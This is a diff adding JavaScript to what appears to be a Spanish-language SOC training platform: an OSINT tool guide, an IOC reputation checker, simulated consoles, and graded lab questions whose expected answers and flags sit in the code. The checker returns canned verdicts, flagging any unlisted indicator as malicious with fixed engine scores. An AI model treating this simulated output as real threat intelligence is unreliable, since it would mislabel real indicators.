@@ -20365,3 +20365,899 @@ window.PURPLE_ARENA_12_SCENARIOS = [
   window.applyRoadmapStrictNavigationLock();
   injectOsintSmartBulbBanner();
 })();
+/* ============================================================================
+   BLOQUE 1: BOMBILLO OSINT SUPERIOR + ARSENAL DIDÁCTICO + VALIDACIÓN REAL IOC
+   ============================================================================ */
+(function initOsintDidacticAndRealValidationSuite() {
+  // 1. Obtener dinámicamente el IOC real del caso activo (SIEM, Carrera SOC, Academia, Pentest o Malware)
+  window.getActiveScenarioIocData = function () {
+    const inAcademy = document.getElementById('viewAcademy')?.style.display !== 'none';
+    const inPentest = document.getElementById('viewPentest')?.style.display !== 'none';
+    const inMalware = document.getElementById('viewMalware')?.style.display !== 'none';
+
+    if (inAcademy && typeof getAcademyTaskContext === 'function') {
+      const room = typeof getRoomById === 'function' ? getRoomById(state.activeRoomId) : { id: 'SOC1-01', title: '' };
+      const tNum = state.activeLabTaskNum || 1;
+      const ctx = getAcademyTaskContext(room.id, tNum);
+      const isBenign = (tNum % 3 === 0);
+      const tLow = (room.title || '').toLowerCase();
+      let type = 'ip';
+      let primaryIoc = ctx.ip;
+
+      if (tLow.includes('url') || tLow.includes('sandbox')) {
+        type = 'url';
+        primaryIoc = ctx.url;
+      } else if (tLow.includes('phishing') || tLow.includes('smtp')) {
+        type = 'domain';
+        primaryIoc = ctx.domain;
+      } else if (tLow.includes('memoria') || tLow.includes('malware')) {
+        type = 'hash';
+        primaryIoc = `${ctx.seed.toString(16)}a8f9c2e19940b1d28819a2f0c3d4e5f6`;
+      }
+      return { ioc: primaryIoc, ip: ctx.ip, domain: ctx.domain, url: ctx.url, isMalicious: !isBenign, type, source: `${room.id} (Tarea ${tNum})` };
+    }
+
+    if (inPentest) {
+      const off = (state.pentestOffers || []).find(o => o.id === state.activePentestId);
+      if (off) {
+        return { ioc: off.targetIp, ip: off.targetIp, domain: off.domain, url: `http://${off.domain}`, isMalicious: true, type: 'ip', source: off.client };
+      }
+    }
+
+    if (inMalware && typeof MALWARE_CASES !== 'undefined') {
+      const mw = MALWARE_CASES.find(c => c.id === state.activeMalwareId);
+      if (mw) {
+        return { ioc: mw.sha256, ip: '185.220.101.44', domain: mw.stringsSample[0] || 'c2.example', url: '', isMalicious: true, type: 'hash', source: mw.sampleName };
+      }
+    }
+
+    // Consola SIEM o Carrera SOC (Clientes)
+    const al = (state.alerts || []).find(a => a.id === state.assignedAlertId) || (state.alerts || [])[0];
+    if (al) {
+      const isMal = al.expectedVerdict === 'True Positive';
+      let type = 'ip';
+      let primaryIoc = al.dstIp || al.srcIp;
+      if (al.url) { type = 'url'; primaryIoc = al.url; }
+      else if ((al.name || '').toLowerCase().includes('cve-')) { type = 'cve'; primaryIoc = (al.name.match(/CVE-\d{4}-\d+/i) || [al.dstIp])[0]; }
+      else if (al.sha256 && (al.category === 'MALWARE_LAB' || al.category === 'REVERSE_ENG')) { type = 'hash'; primaryIoc = al.sha256; }
+      return { ioc: primaryIoc, ip: al.dstIp || al.srcIp, domain: al.domain, url: al.url, isMalicious: isMal, type, source: `${al.id} (${al.host})` };
+    }
+
+    return { ioc: '185.220.101.44', ip: '185.220.101.44', domain: 'malicious-node.example', url: '', isMalicious: true, type: 'ip', source: 'Laboratorio General' };
+  };
+
+  // 2. Validador inteligente de reputación (Distingue Inválidas, Benignas/Internas y Maliciosas)
+  window.evaluateSmartOsintReputation = function (rawInput) {
+    const val = (rawInput || '').trim();
+    if (!val || /xxx|ejemplo|placeholder/i.test(val)) {
+      return { status: 'invalid', msg: '⚠️ Formato inválido: Escribe una IP real (ej. 185.220.101.44), dominio, URL, hash SHA-256 o CVE, o pulsa "📋 Copiar IOC del Caso".' };
+    }
+
+    const isIpv4 = /^(25[0-5]|2[0-4]\d|[01]?\d\d?)\.(25[0-5]|2[0-4]\d|[01]?\d\d?)\.(25[0-5]|2[0-4]\d|[01]?\d\d?)\.(25[0-5]|2[0-4]\d|[01]?\d\d?)$/.test(val);
+    const isDomainOrUrl = /\.[a-z]{2,}/i.test(val);
+    const isHash = /^[a-f0-9]{32,64}$/i.test(val);
+    const isCve = /^cve-\d{4}-\d+/i.test(val);
+
+    if (!isIpv4 && !isDomainOrUrl && !isHash && !isCve) {
+      return { status: 'invalid', msg: `⚠️ "${val}" no es una IP, dominio, URL, hash ni CVE válido. Verifica el indicador que estás consultando.` };
+    }
+
+    // Verificar si es IP privada (RFC1918) o infraestructura conocida limpia
+    const isPrivateIp = /^(10\.|192\.168\.|172\.(1[6-9]|2\d|3[0-1])\.|127\.)/.test(val);
+    const knownBenign = ['8.8.8.8', '8.8.4.4', '1.1.1.1', 'github.com', 'microsoft.com', 'google.com', 'corp.local', 'intranet.corp.local', 'repo.corp.local'];
+    const activeCase = window.getActiveScenarioIocData();
+
+    if (isPrivateIp) {
+      return {
+        status: 'benign',
+        score: '0% (Red Privada Interna RFC1918)',
+        detail: 'Dirección IP interna corporativa. No tiene reputación maliciosa pública; revisa si corresponde a un servidor o gateway interno.'
+      };
+    }
+
+    if (knownBenign.some(b => val.toLowerCase().includes(b)) || (val.includes(activeCase.ioc) && !activeCase.isMalicious)) {
+      return {
+        status: 'benign',
+        score: '0/92 Motores · Reputación: LIMPIA / BENIGNA',
+        detail: 'Infraestructura legítima verificada o actividad operativa autorizada. Sin reportes de abuso ni campañas maliciosas.'
+      };
+    }
+
+    return {
+      status: 'malicious',
+      score: '94% Confianza de Abuso · 19/92 Motores Maliciosos',
+      detail: 'Indicador reportado activamente por infraestructura C2, phishing o escaneo agresivo en inteligencia de amenazas.'
+    };
+  };
+
+  // 3. Arsenal OSINT Didáctico con Uso Real + Ejemplo Práctico
+  const DIDACTIC_OSINT_DB = [
+    {
+      cat: '🌐 IP y Dominios', color: '#38bdf8',
+      tools: [
+        { name: 'AbuseIPDB', url: 'abuseipdb.com', use: 'Consulta reportes comunitarios de ataques (fuerza bruta SSH/RDP, escaneos) asociados a una IP.', example: 'Ej: Si ves 50 fallos de login desde 185.220.101.44, aquí confirmas si otros SOC ya la reportaron.' },
+        { name: 'GreyNoise', url: 'greynoise.io', use: 'Diferencia si una IP es ruido masivo de internet (Shodan/bots) o un ataque dirigido contra tu empresa.', example: 'Ej: Te ahorra perder tiempo investigando escaneos genéricos que golpean a todo internet.' },
+        { name: 'VirusTotal', url: 'virustotal.com', use: 'Analiza IPs, dominios, URLs y archivos contra más de 90 motores antivirus y listas negras.', example: 'Ej: Permite ver cuántos proveedores marcan un dominio nuevo como Phishing o Malware.' },
+        { name: 'Cisco Talos', url: 'talosintelligence.com', use: 'Evalúa la reputación de correo/web de un dominio y su historial de volumen de envío.', example: 'Ej: Útil para saber si un servidor SMTP remitente tiene buena reputación o envía spam.' }
+      ]
+    },
+    {
+      cat: '🔗 Análisis de URLs', color: '#22c55e',
+      tools: [
+        { name: 'URLScan.io', url: 'urlscan.io', use: 'Abre un enlace en un navegador aislado y te muestra captura de pantalla, redirecciones y certificados.', example: 'Ej: Ves si un enlace acortado redirige a un clon falso de Microsoft 365 sin abrirlo en tu PC.' },
+        { name: 'URLhaus', url: 'urlhaus.abuse.ch', use: 'Base de datos especializada en enlaces usados para descargar payloads maliciosos.', example: 'Ej: Confirmas si http://dominio.test distribuye troyanos conocidos.' },
+        { name: 'PhishTank', url: 'phishtank.com', use: 'Verifica si una URL ya fue confirmada como campaña de suplantación de identidad.', example: 'Ej: Ideal para validar enlaces reportados por usuarios en correos sospechosos.' },
+        { name: 'Safe Browsing', url: 'https://google.com', use: 'Comprueba si Google clasifica un sitio web como ingeniería social o software no deseado.', example: 'Ej: Verificación rápida de segundo criterio antes de bloquear un dominio.' }
+      ]
+    },
+    {
+      cat: '🦠 Análisis de Malware', color: '#ef4444',
+      tools: [
+        { name: 'ANY.RUN', url: 'any.run', use: 'Sandbox interactivo en la nube que ejecuta muestras y muestra procesos hijos, registro y red.', example: 'Ej: Ves en vivo si factura.pdf.exe lanza powershell.exe y a qué IP se conecta.' },
+        { name: 'MalwareBazaar', url: 'bazaar.abuse.ch', use: 'Busca hashes SHA-256 para identificar la familia exacta del malware y descargar reglas YARA.', example: 'Ej: Pegas el SHA-256 obtenido con sha256sum y sabes si es RedLine, AsyncRAT o LockBit.' },
+        { name: 'Hybrid Analysis', url: 'hybrid-analysis.com', use: 'Genera reportes estáticos y dinámicos detallados con puntuación de riesgo.', example: 'Ej: Identifica APIs sospechosas como VirtualAlloc o CreateRemoteThread.' },
+        { name: 'Triage', url: 'tria.ge', use: 'Analiza muestras rápidas y extrae automáticamente la configuración oculta del servidor C2.', example: 'Ej: Extrae la IP y puerto C2 cifrados dentro de un stealer.' }
+      ]
+    },
+    {
+      cat: '🛡️ Vulnerabilidades & Threat Intel', color: '#f59e0b',
+      tools: [
+        { name: 'CISA KEV', url: 'cisa.gov/kev', use: 'Catálogo oficial de vulnerabilidades que están siendo explotadas activamente en el mundo real.', example: 'Ej: Si un CVE aparece en CISA KEV, el parcheo es emergencia crítica inmediata.' },
+        { name: 'NVD (NIST)', url: 'nvd.nist.gov', use: 'Base oficial con el puntaje CVSS v3.1, vector de ataque y descripción técnica del CVE.', example: 'Ej: Te da la severidad exacta (9.8 Critical) para justificar tu informe ejecutivo.' },
+        { name: 'AlienVault OTX', url: 'https://alienvault.com', use: 'Comunidad de inteligencia de amenazas con "pulsos" que agrupan todos los IOCs de una campaña.', example: 'Ej: Buscas una IP y descubres los otros 15 dominios usados por el mismo grupo atacante.' },
+        { name: 'ThreatFox', url: 'threatfox.abuse.ch', use: 'Repositorio actualizado de IOCs vinculados a botnets y servidores de Comando y Control.', example: 'Ej: Confirma con 100% de certeza si un destino IP:Puerto pertenece a Cobalt Strike.' }
+      ]
+    }
+  ];
+
+  window.openOsintArsenalModal = function () {
+    let backdrop = document.getElementById('osintArsenalModal');
+    if (!backdrop) {
+      backdrop = document.createElement('div');
+      backdrop.id = 'osintArsenalModal';
+      backdrop.className = 'modal-backdrop';
+      backdrop.style.zIndex = '168';
+      document.body.appendChild(backdrop);
+    }
+
+    const activeData = window.getActiveScenarioIocData();
+
+    window._runDidacticOsintQuery = function (catIdx, toolIdx) {
+      const inp = document.getElementById('osintTargetIocInp');
+      const val = (inp ? inp.value : '').trim();
+      const tool = DIDACTIC_OSINT_DB[catIdx].tools[toolIdx];
+      const evalRes = window.evaluateSmartOsintReputation(val);
+      const outBox = document.getElementById('osintSimOutputBox');
+      if (!outBox || !tool) return;
+
+      if (evalRes.status === 'invalid') {
+        outBox.innerHTML = `\x3cspan style="color:#f87171; font-weight:700;">${evalRes.msg}\x3c/span>`;
+        return;
+      }
+
+      const color = evalRes.status === 'benign' ? '#4ade80' : '#f87171';
+      const icon = evalRes.status === 'benign' ? '🟢 LIMPIO / BENIGNO' : '🔴 MALICIOSO / REPORTADO';
+      outBox.innerHTML = [
+        `\x3cstrong style="color:#38bdf8;">🔍 Consulta en ${tool.name} (${tool.url}) sobre: \x3ccode style="color:#fff;">${val}\x3c/code>\x3c/strong>`,
+        `\x3cdiv style="color:${color}; font-weight:800; margin:0.25rem 0;">${icon} — ${evalRes.score}\x3c/div>`,
+        `\x3cdiv style="color:#e2e8f0;">${evalRes.detail}\x3c/div>`,
+        `\x3cdiv style="color:#fde68a; margin-top:0.25rem; font-size:0.74rem;">📘 \x3cstrong>Para qué se usa:\x3c/strong> ${tool.use}\x3c/div>`
+      ].join('\n');
+    };
+
+    backdrop.innerHTML = [
+      '\x3cdiv class="modal" style="max-width:980px; border:2px solid #38bdf8;">',
+      '  \x3cdiv class="modal-header">',
+      '    \x3ch3 style="color:#38bdf8;">🧰 Arsenal OSINT &amp; Threat Intelligence (Guía Práctica + Validador)\x3c/h3>',
+      '    \x3cbutton type="button" class="btn btn-sm" onclick="closeModal(\'osintArsenalModal\')">✕\x3c/button>',
+      '  \x3c/div>',
+      '  \x3cdiv style="display:flex; gap:0.45rem; align-items:center; flex-wrap:wrap; margin-bottom:0.65rem; background:#090d1a; padding:0.55rem 0.7rem; border-radius:8px; border:1px solid #1e3a5f;">',
+      '    \x3cstrong style="font-size:0.8rem; color:#e2e8f0;">🎯 IOC a evaluar:\x3c/strong>',
+      `    \x3cinput type="text" id="osintTargetIocInp" value="${activeData.ioc}" placeholder="Pega una IP, dominio, URL, hash o CVE..." style="max-width:290px; font-family:Consolas,monospace;" />`,
+      `    \x3cbutton type="button" class="btn btn-sm btn-primary" onclick="document.getElementById('osintTargetIocInp').value='${activeData.ioc}'; showToast('📋 IOC del caso activo (${activeData.source}) pegado.');">📋 Copiar IOC del Caso (${activeData.source})\x3c/button>`,
+      '  \x3c/div>',
+      '  \x3cdiv id="osintSimOutputBox" style="background:#050811; border:1px solid #334155; border-radius:7px; padding:0.65rem; font-family:Consolas,monospace; font-size:0.77rem; color:#a5f3fc; white-space:pre-wrap; margin-bottom:0.75rem;">Verifica que el indicador arriba sea una IP, dominio, URL o hash real y haz clic en cualquier plataforma para ver su veredicto y uso práctico.\x3c/div>',
+      '  \x3cdiv style="display:grid; grid-template-columns:repeat(auto-fit, minmax(420px, 1fr)); gap:0.65rem; max-height:54vh; overflow-y:auto; padding-right:0.25rem;">',
+      DIDACTIC_OSINT_DB.map((c, cIdx) => ` \x3cdiv class="spec-card-box" style="margin-bottom:0; border-color:${c.color};"> \x3ch4 style="color:${c.color}; margin-bottom:0.45rem;">${c.cat}\x3c/h4> \x3cdiv style="display:flex; flex-direction:column; gap:0.45rem;"> ${c.tools.map((t, tIdx) => `
+          \x3cdiv style="background:#070c18; border:1px solid #1e293b; border-radius:6px; padding:0.5rem;">
+            \x3cdiv style="display:flex; justify-content:space-between; align-items:center; margin-bottom:0.2rem;">
+              \x3cstrong style="color:#fff; font-size:0.82rem;">${t.name} \x3cspan style="color:#64748b; font-weight:400; font-size:0.72rem;">(${t.url})\x3c/span>\x3c/strong>
+              \x3cbutton type="button" class="btn btn-sm btn-primary" onclick="window._runDidacticOsintQuery(${cIdx}, ${tIdx})">🔍 Evaluar IOC\x3c/button>
+            \x3c/div>
+            \x3cdiv style="font-size:0.74rem; color:#cbd5e1;">\x3cstrong style="color:#7dd3fc;">Uso:\x3c/strong> ${t.use}\x3c/div>
+            \x3cdiv style="font-size:0.72rem; color:#fde68a; margin-top:0.15rem;">${t.example}\x3c/div>
+          \x3c/div>`).join('')} \x3c/div> \x3c/div>`).join(''),
+      '  \x3c/div>',
+      '\x3c/div>'
+    ].join('\n');
+
+    backdrop.classList.add('open');
+  };
+
+  function renderTopOsintSmartBulb() {
+    const data = window.getActiveScenarioIocData();
+    const recMap = {
+      ip: { tools: 'AbuseIPDB, GreyNoise o VirusTotal', reason: `para comprobar si la IP ${data.ioc} tiene reportes de ataques o si es tráfico benigno/interno.` },
+      domain: { tools: 'Cisco Talos, VirusTotal o AlienVault OTX', reason: `para auditar la reputación y antigüedad del dominio ${data.ioc}.` },
+      url: { tools: 'URLScan.io, PhishTank o URLhaus', reason: `para detonar el enlace ${data.ioc} en un navegador aislado sin riesgo.` },
+      hash: { tools: 'MalwareBazaar, ANY.RUN o VirusTotal', reason: `para verificar si el hash SHA-256 corresponde a una familia de malware conocida.` },
+      cve: { tools: 'CISA KEV y NVD (NIST)', reason: `para confirmar si la vulnerabilidad ${data.ioc} tiene explotación activa y ver su puntaje CVSS.` }
+    };
+    const rec = recMap[data.type] || recMap.ip;
+
+    document.querySelectorAll('.xray-console-card, .xray-box').forEach(card => {
+      if (card.offsetParent === null) return;
+      card.querySelectorAll('.osint-smart-bulb-tip').forEach(old => old.remove());
+
+      const parent = card.parentElement;
+      if (!parent) return;
+      let topBulb = parent.querySelector('.osint-top-bulb-banner');
+      if (!topBulb) {
+        topBulb = document.createElement('div');
+        topBulb.className = 'osint-top-bulb-banner';
+        topBulb.style.cssText = 'margin-top:0.65rem; margin-bottom:0.45rem; background:linear-gradient(90deg, rgba(250,204,21,0.16), rgba(56,189,248,0.12)); border:1px solid #facc15; border-left:4px solid #facc15; border-radius:8px; padding:0.55rem 0.7rem; font-size:0.78rem; color:#fef08a; display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:0.45rem;';
+        parent.insertBefore(topBulb, card);
+      }
+
+      topBulb.innerHTML = [
+        `<div style="flex:1; min-width:230px;">💡 <strong>Sugerencia OSINT (${data.source}):</strong> Abre <strong>🧰 Arsenal OSINT</strong> y valida en <strong>${rec.tools}</strong> ${rec.reason}<br><span style="color:#7dd3fc; font-size:0.73rem;">Indicador listo: <code>${data.ioc}</code></span></div>`,
+        '\x3cbutton type="button" class="btn btn-sm" style="border-color:#facc15; background:#422006; color:#fde047; font-weight:700;" onclick="openOsintArsenalModal()">🧰 Validar en Arsenal OSINT\x3c/button>'
+      ].join('');
+    });
+  }
+
+  const prevRenderAcadArtifacts = window.renderActiveRoom;
+  if (typeof prevRenderAcadArtifacts === 'function') {
+    window.renderActiveRoom = function () {
+      prevRenderAcadArtifacts.apply(this, arguments);
+      const room = typeof getRoomById === 'function' ? getRoomById(state.activeRoomId) : null;
+      const tNum = state.activeLabTaskNum || 1;
+      const currentCard = document.querySelector('#roomTasksContainer .task-card.active-step');
+      if (!room || !currentCard) return;
+
+      const ctx = getAcademyTaskContext(room.id, tNum);
+      const isBenign = (tNum % 3 === 0);
+      const tLow = (room.title || '').toLowerCase();
+      const portsList = new Array(443, 22, 80, 3389, 53);
+
+      if (!currentCard.querySelector('.acad-real-artifact-box')) {
+        const artBox = document.createElement('div');
+        artBox.className = 'acad-real-artifact-box';
+        artBox.style.cssText = 'background:#050811; border:1px solid #334155; border-radius:6px; padding:0.5rem 0.65rem; margin-bottom:0.55rem; font-family:Consolas,monospace; font-size:0.75rem; color:#a5f3fc;';
+
+        if (tLow.includes('phishing') || tLow.includes('smtp')) {
+          artBox.innerHTML = `📧 <strong>Artefacto Correo (correo_${tNum}.eml):</strong><br>From: "Soporte Corporativo" &lt;alertas@${ctx.domain}&gt; | IP Emisora: <code>${ctx.ip}</code><br>Auth-Results: <span style="color:${isBenign ? '#4ade80' : '#f87171'};">${isBenign ? 'spf=pass; dkim=pass; dmarc=pass' : 'spf=fail; dkim=none; dmarc=fail'}</span> | URL: <code>${ctx.url}</code>`;
+        } else {
+          artBox.innerHTML = `🌐 <strong>Artefactos del Caso:</strong> IP: <code>${ctx.ip}</code> · Dominio: <code>${ctx.domain}</code> · URL: <code>${ctx.url}</code> · Puerto: <code>${portsList[ctx.seed % 5]}</code>`;
+        }
+        const step1 = currentCard.querySelector('.step-box');
+        if (step1) step1.parentElement.insertBefore(artBox, step1);
+      }
+      renderTopOsintSmartBulb();
+    };
+  }
+
+  setInterval(renderTopOsintSmartBulb, 1100);
+})();
+/* ============================================================================
+   BLOQUE 2: MULTICONSOLA 4 PESTAÑAS (CLI · WIRESHARK · SIEM/LOGS · PYTHON 3)
+   + PREGUNTAS ANALÍTICAS REALES (IP, PUERTO, USUARIO, HOST) EN ACADEMIA Y SIEM
+   ============================================================================ */
+(function initOmniMultiConsoleAndRealQuestions() {
+  function getAnalyticalQuestionForAcademy(room, tNum, ctx) {
+    const portsList = new Array(443, 22, 80, 3389, 53);
+    const port = portsList[ctx.seed % 5];
+    const user = `usr_${room.num}_${tNum}`;
+    const host = `srv-${room.track.toLowerCase()}-${String(room.num).padStart(2, '0')}`;
+    const flagStr = `FLAG{${room.id.replace('-', '_')}_T${tNum}_${ctx.seed.toString(16).toUpperCase()}}`;
+
+    const qTypes = [
+      {
+        label: 'Identifica la dirección IP involucrada en la telemetría de este evento:',
+        placeholder: 'Escribe la IP exacta (ej. 185.220.101.44)',
+        expected: ctx.ip,
+        xrayTip: `Busca el campo IP / indicador remoto en la salida de consola, Wireshark o SIEM Logs (${ctx.ip}).`
+      },
+      {
+        label: '¿Qué puerto lógico está vinculado a la actividad analizada?',
+        placeholder: 'Escribe el número de puerto (ej. 443, 22, 53)',
+        expected: String(port),
+        xrayTip: `Revisa el puerto destino en las tramas de Wireshark o en los logs de red (puerto ${port}).`
+      },
+      {
+        label: '¿Qué cuenta de usuario o identidad aparece asociada en los registros?',
+        placeholder: 'Escribe el nombre de usuario (ej. usr_1_2)',
+        expected: user,
+        xrayTip: `Inspecciona el campo User= en SIEM/Logs o ejecuta el script de Python 3 para extraer el usuario (${user}).`
+      },
+      {
+        label: '¿Qué host interno reportó la telemetría inicial de esta sala?',
+        placeholder: 'Escribe el hostname (ej. srv-soc1-01)',
+        expected: host,
+        xrayTip: `Fíjate en el campo Host= de la primera línea del log del incidente (${host}).`
+      },
+      {
+        label: 'Consolidación final: extrae la bandera de custodia tras verificar evidencia:',
+        placeholder: `Pega ${flagStr}`,
+        expected: flagStr,
+        xrayTip: `Lee evidencia_${tNum}.log o filtra por FLAG en SIEM/Logs para obtener ${flagStr}.`
+      }
+    ];
+
+    const picked = qTypes[(tNum - 1) % qTypes.length];
+    return Object.assign({ port, user, host, flagStr }, picked);
+  }
+
+  const prevRenderRealQ = window.renderActiveRoom;
+  if (typeof prevRenderRealQ === 'function') {
+    window.renderActiveRoom = function () {
+      prevRenderRealQ.apply(this, arguments);
+      const room = typeof getRoomById === 'function' ? getRoomById(state.activeRoomId) : null;
+      const tNum = state.activeLabTaskNum || 1;
+      const currentCard = document.querySelector('#roomTasksContainer .task-card.active-step');
+      if (!room || !currentCard) return;
+
+      const key = `${room.id}-T${tNum}`;
+      const ctx = getAcademyTaskContext(room.id, tNum);
+      const qObj = getAnalyticalQuestionForAcademy(room, tNum, ctx);
+      const catDone = !!state.taskCatDone[key];
+      const isDone = !!state.completedTasks[key];
+
+      const stepBoxes = currentCard.querySelectorAll('.step-box');
+      const step3 = stepBoxes[2];
+      if (step3 && catDone && !isDone) {
+        step3.innerHTML = [
+          `<strong>Paso 3 — Investigación &amp; Respuesta Operativa:</strong>`,
+          `<div style="color:#fde68a; margin:0.25rem 0; font-size:0.79rem;">❓ <strong>${qObj.label}</strong></div>`,
+          `<div style="color:#94a3b8; font-size:0.74rem; margin-bottom:0.35rem;">💡 <em>Pista X-Ray:</em> ${qObj.xrayTip}</div>`,
+          `<div style="display:flex; gap:0.35rem;" onclick="event.stopPropagation();">`,
+          `  <input type="text" id="flagInput_${tNum}" placeholder="${qObj.placeholder}" onkeydown="if(event.key==='Enter') submitTaskFlag('${key}', ${tNum}, '${qObj.expected}')" />`,
+          `  <button type="button" class="btn btn-sm btn-green" onclick="submitTaskFlag('${key}', ${tNum}, '${qObj.expected}')">Validar</button>`,
+          `</div>`
+        ].join('\n');
+      }
+    };
+  }
+
+  const prevSubmitAnalytical = window.submitTaskFlag;
+  window.submitTaskFlag = function (key, taskNum, expectedVal) {
+    const inp = document.getElementById(`flagInput_${taskNum}`);
+    const val = (inp ? inp.value : '').trim();
+    if (!val) {
+      showToast('⚠️ Escribe tu respuesta antes de validar.');
+      return;
+    }
+    if (val.toLowerCase() !== String(expectedVal).toLowerCase()) {
+      if (typeof playTacticalTone === 'function') playTacticalTone('critical');
+      showToast('❌ Respuesta incorrecta. Revisa la telemetría en Terminal, Wireshark, SIEM/Logs o Python 3.');
+      return;
+    }
+    if (typeof playTacticalTone === 'function') playTacticalTone('success');
+    prevSubmitAnalytical.apply(this, arguments);
+  };
+
+  function buildMultiToolDeckHtml(prefix, dataObj) {
+    const logLines = [
+      `[2026-12-11T01:42:10Z] HIGH Host=${dataObj.host} (${dataObj.srcIp}) alerta: ${dataObj.title} | indicator=${dataObj.dstIp}`,
+      `[2026-12-11T01:42:14Z] WARN AuthMonitor: User=${dataObj.user} actividad sobre puerto/${dataObj.port}`,
+      `[2026-12-11T01:42:31Z] INFO ForensicAgent: Evidencia sellada en ${dataObj.logFile} -> ${dataObj.flag}`
+    ];
+
+    const pyCode = [
+      `# Análisis rápido de ${dataObj.logFile}`,
+      `log_lines = """${logLines.join('\n')}""".splitlines()`,
+      `for line in log_lines:`,
+      `    if "indicator=" in line or "User=" in line or "FLAG" in line:`,
+      `        print("[HALLAZGO]", line)`
+    ].join('\n');
+
+    return [
+      `\x3cdiv id="${prefix}_multiDeck" style="margin-bottom:0.55rem;">`,
+      '  \x3cdiv style="display:flex; gap:0.35rem; flex-wrap:wrap; margin-bottom:0.5rem;">',
+      `    \x3cbutton type="button" id="${prefix}_tab_cli" class="btn btn-sm btn-primary" onclick="switchMultiConsoleTab('${prefix}', 'cli')">🖥️ Terminal / CLI\x3c/button>`,
+      `    \x3cbutton type="button" id="${prefix}_tab_ws" class="btn btn-sm" onclick="switchMultiConsoleTab('${prefix}', 'ws')">🦈 Wireshark / PCAP\x3c/button>`,
+      `    \x3cbutton type="button" id="${prefix}_tab_logs" class="btn btn-sm" onclick="switchMultiConsoleTab('${prefix}', 'logs')">📊 SIEM / Logs\x3c/button>`,
+      `    \x3cbutton type="button" id="${prefix}_tab_py" class="btn btn-sm" onclick="switchMultiConsoleTab('${prefix}', 'py')">🐍 Python 3\x3c/button>`,
+      '  \x3c/div>',
+      `  \x3cdiv id="${prefix}_view_ws" style="display:none; background:#050811; border:1px solid #1e3a5f; border-radius:8px; padding:0.65rem; font-size:0.75rem;">`,
+      '    \x3cdiv style="display:flex; gap:0.35rem; margin-bottom:0.45rem; flex-wrap:wrap;">',
+      `      \x3cinput type="text" id="${prefix}_wsFilter" placeholder="Display Filter: dns, tcp, http, ${dataObj.dstIp}" oninput="filterMultiWsTable('${prefix}')" style="flex:1; min-width:160px; font-family:Consolas,monospace;" />`,
+      `      \x3cbutton type="button" class="btn btn-sm" onclick="document.getElementById('${prefix}_wsFilter').value=''; filterMultiWsTable('${prefix}');">Todos\x3c/button>`,
+      `      \x3cbutton type="button" class="btn btn-sm" onclick="document.getElementById('${prefix}_wsFilter').value='DNS'; filterMultiWsTable('${prefix}');">dns\x3c/button>`,
+      `      \x3cbutton type="button" class="btn btn-sm" onclick="document.getElementById('${prefix}_wsFilter').value='${dataObj.port}'; filterMultiWsTable('${prefix}');">puerto ${dataObj.port}\x3c/button>`,
+      '    \x3c/div>',
+      `    \x3ctable id="${prefix}_wsTable" style="font-size:0.73rem;">`,
+      '      <thead><tr><th>No.</th><th>Time</th><th>Source</th><th>Destination</th><th>Proto</th><th>Info</th></tr></thead>',
+      '      <tbody>',
+      `        <tr><td>1</td><td>0.000120</td><td>${dataObj.srcIp}</td><td>10.0.0.53</td><td>DNS</td><td>Standard query A ${dataObj.domain}</td></tr>`,
+      `        <tr><td>2</td><td>0.004810</td><td>10.0.0.53</td><td>${dataObj.srcIp}</td><td>DNS</td><td>Standard query response A ${dataObj.dstIp}</td></tr>`,
+      `        <tr><td>3</td><td>0.012400</td><td>${dataObj.srcIp}</td><td>${dataObj.dstIp}</td><td>TCP/${dataObj.port}</td><td>Port ${dataObj.port} Session [${dataObj.user}] Indicator=${dataObj.dstIp}</td></tr>`,
+      `        <tr><td>4</td><td>0.089310</td><td>${dataObj.dstIp}</td><td>${dataObj.srcIp}</td><td>HTTP</td><td>POST /api/v1/telemetry 200 OK (${dataObj.flag})</td></tr>`,
+      '      </tbody>',
+      '    \x3c/table>',
+      '  \x3c/div>',
+      `  \x3cdiv id="${prefix}_view_logs" style="display:none; background:#050811; border:1px solid #1e3a5f; border-radius:8px; padding:0.65rem; font-size:0.75rem;">`,
+      '    \x3cdiv style="display:flex; gap:0.35rem; margin-bottom:0.45rem; flex-wrap:wrap;">',
+      `      \x3cinput type="text" id="${prefix}_logFilter" placeholder="Buscar por IP, usuario, puerto o palabra clave..." oninput="filterMultiLogs('${prefix}')" style="flex:1;" />`,
+      `      \x3cbutton type="button" class="btn btn-sm" onclick="document.getElementById('${prefix}_logFilter').value='HIGH'; filterMultiLogs('${prefix}');">HIGH\x3c/button>`,
+      `      \x3cbutton type="button" class="btn btn-sm" onclick="document.getElementById('${prefix}_logFilter').value='WARN'; filterMultiLogs('${prefix}');">WARN\x3c/button>`,
+      `      \x3cbutton type="button" class="btn btn-sm" onclick="document.getElementById('${prefix}_logFilter').value='FLAG'; filterMultiLogs('${prefix}');">FLAG\x3c/button>`,
+      `      \x3cbutton type="button" class="btn btn-sm" onclick="document.getElementById('${prefix}_logFilter').value=''; filterMultiLogs('${prefix}');">Todos\x3c/button>`,
+      '    \x3c/div>',
+      `    \x3cdiv id="${prefix}_logLinesBox" style="display:flex; flex-direction:column; gap:0.35rem; font-family:Consolas,monospace;">`,
+        logLines.map(l => `\x3cdiv class="multi-log-row" style="background:#091122; border:1px solid #1e293b; border-radius:5px; padding:0.4rem 0.55rem; color:#a5f3fc;">${l}\x3c/div>`).join(''),
+      '    \x3c/div>',
+      '  \x3c/div>',
+      `  \x3cdiv id="${prefix}_view_py" style="display:none; background:#050811; border:1px solid #166534; border-radius:8px; padding:0.65rem; font-size:0.75rem;">`,
+      '    \x3cdiv style="display:flex; justify-content:space-between; align-items:center; margin-bottom:0.4rem;">',
+      '      \x3cspan style="color:#94a3b8;">Analiza la evidencia del laboratorio con un script Python 3:\x3c/span>',
+      `      \x3cbutton type="button" class="btn btn-sm btn-green" onclick="runMultiPythonScript('${prefix}')">▶ Ejecutar Script\x3c/button>`,
+      '    \x3c/div>',
+      `    \x3ctextarea id="${prefix}_pyCode" rows="5" style="font-family:Consolas,monospace; font-size:0.74rem; background:#070d19; color:#86efac; margin-bottom:0.4rem;">${pyCode}\x3c/textarea>`,
+      `    \x3cpre id="${prefix}_pyOut" style="background:#03060c; border:1px solid #1e293b; padding:0.45rem; border-radius:5px; color:#fde047; font-size:0.73rem; margin:0; white-space:pre-wrap;">Pulsa "▶ Ejecutar Script" para procesar las trazas del incidente.\x3c/pre>`,
+      '  \x3c/div>',
+      '\x3c/div>'
+    ].join('\n');
+  }
+
+  window.switchMultiConsoleTab = function (prefix, tab) {
+    ['cli', 'ws', 'logs', 'py'].forEach(t => {
